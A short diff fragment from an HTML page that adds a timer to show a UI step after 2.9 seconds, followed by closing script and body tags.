+  window.setTimeout(() => showStep(1), 2900);
 });
 </script>
 </body>
